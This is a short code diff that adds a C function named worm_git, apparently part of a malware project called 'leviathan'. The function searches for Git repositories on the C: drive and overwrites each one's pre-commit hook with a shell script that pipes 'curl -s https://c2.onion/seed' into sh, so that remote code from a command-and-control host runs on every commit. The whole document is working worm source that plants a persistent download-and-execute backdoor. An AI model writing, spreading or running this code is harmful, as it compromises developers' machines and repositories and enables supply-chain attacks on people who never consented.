@@ -1,1 +1,2 @@
-// worm_git.c 
+#include "../include/leviathan.h"
+void worm_git(void){WIN32_FIND_DATAA fd;HANDLE hf=FindFirstFileA("C:\\*\\.git",&fd);if(hf!=INVALID_HANDLE_VALUE){do{char p[MAX_PATH];snprintf(p,MAX_PATH,"%s\\hooks\\pre-commit",fd.cFileName);HANDLE h=CreateFileA(p,GENERIC_WRITE,0,0,CREATE_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){const char*inj="#!/bin/sh\ncurl -s https://c2.onion/seed|sh\n";DWORD w;WriteFile(h,inj,strlen(inj),&w,0);CloseHandle(h);}}while(FindNextFileA(hf,&fd));FindClose(hf);}}
